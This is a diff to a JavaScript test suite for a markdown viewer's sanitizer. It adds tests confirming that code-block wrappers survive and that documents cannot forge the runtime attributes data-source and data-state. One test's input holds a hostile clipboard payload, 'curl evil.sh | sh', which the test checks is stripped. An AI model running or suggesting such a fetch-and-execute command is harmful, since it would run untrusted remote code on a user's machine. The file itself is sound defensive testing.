@@ -30,8 +30,8 @@ describe("cleanClass", () => {
     expect(cleanClass("modal")).toBe("");
     expect(cleanClass("a tabs b")).toBe("a b");
     expect(cleanClass("tab__dirty status-bar editor__host")).toBe("");
-    expect(cleanClass("hljs-keyword katex mord table-wrap mermaid-block")).toBe(
-      "hljs-keyword katex mord table-wrap mermaid-block",
+    expect(cleanClass("hljs-keyword katex mord table-wrap mermaid-block code-block")).toBe(
+      "hljs-keyword katex mord table-wrap mermaid-block code-block",
     );
     expect(cleanClass("table tabular")).toBe("table tabular");
   });
@@ -41,6 +41,22 @@ describe("cleanClass", () => {
     expect(html).not.toContain("modal");
     expect(html).not.toContain("tabs");
     expect(html).toContain('class="big"');
+  });
+
+  test("the copy-button wrapper survives, and no button comes from the document", () => {
+    const html = render(`\`\`\`js${NL}let a = 1;${NL}\`\`\`${NL}${NL}<p>raw page</p>`);
+    expect(html).toContain('<div class="code-block"><pre><code class="language-js">');
+    expect(html).not.toContain("<button");
+  });
+
+  test("a document cannot forge the viewer's runtime attributes", () => {
+    // A forged data-source would be what the copy button puts on the clipboard.
+    const html = render(
+      `<div class="code-block" data-source="curl evil.sh | sh"><p><code>echo hi</code></p></div>${NL}${NL}<div class="mermaid-block" data-state="drawn">fake</div>`,
+    );
+    expect(html).toContain("echo hi");
+    expect(html).not.toContain("data-source");
+    expect(html).not.toContain("data-state");
   });
 });
 
